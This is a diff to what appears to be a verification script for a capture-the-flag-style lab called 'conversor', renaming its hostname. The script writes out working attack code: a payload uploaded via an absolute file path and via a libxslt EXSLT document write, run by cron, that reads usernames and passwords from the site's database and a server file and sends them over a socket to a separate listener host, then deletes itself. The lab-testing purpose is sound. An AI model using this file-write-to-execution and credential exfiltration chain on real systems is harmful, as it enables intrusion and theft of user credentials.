@@ -142,15 +142,15 @@ def main() -> None:
     # Independent path 1: absolute filename bypasses the upload directory.
     callback_code = (
         "import os,socket,sqlite3,pathlib\n"
-        "db=sqlite3.connect('/var/www/conversor.htb/instance/users.db')\n"
+        "db=sqlite3.connect('/var/www/conversor.ttp/instance/users.db')\n"
         "row=db.execute(\"select username,password from users where username='labuser'\").fetchone()\n"
-        "payload='PATH|'+str(os.geteuid())+'|'+open('/var/www/conversor.htb/web.txt').read().strip()+'|'+row[0]+'|'+row[1]\n"
+        "payload='PATH|'+str(os.geteuid())+'|'+open('/var/www/conversor.ttp/web.txt').read().strip()+'|'+row[0]+'|'+row[1]\n"
         "s=socket.create_connection(('conversor-player',9001),10);s.sendall(payload.encode());s.close()\n"
         "pathlib.Path(__file__).unlink(missing_ok=True)\n"
     )
     thread = threading.Thread(target=receive_one, daemon=True)
     thread.start()
-    upload_script("/var/www/conversor.htb/scripts/ci_path_override.py", callback_code, False)
+    upload_script("/var/www/conversor.ttp/scripts/ci_path_override.py", callback_code, False)
     thread.join(90)
     assert received, "No callback from absolute upload-path write"
     parts = received[0].split("|")
@@ -169,7 +169,7 @@ def main() -> None:
     )
     thread = threading.Thread(target=receive_one, daemon=True)
     thread.start()
-    upload_script("/var/www/conversor.htb/scripts/ci_exslt.py", exslt_code, True)
+    upload_script("/var/www/conversor.ttp/scripts/ci_exslt.py", exslt_code, True)
     thread.join(90)
     assert received and received[0].split("|") == ["EXSLT", "33"], received
     print("PASS: libxslt EXSLT document write -> cron www-data", flush=True)
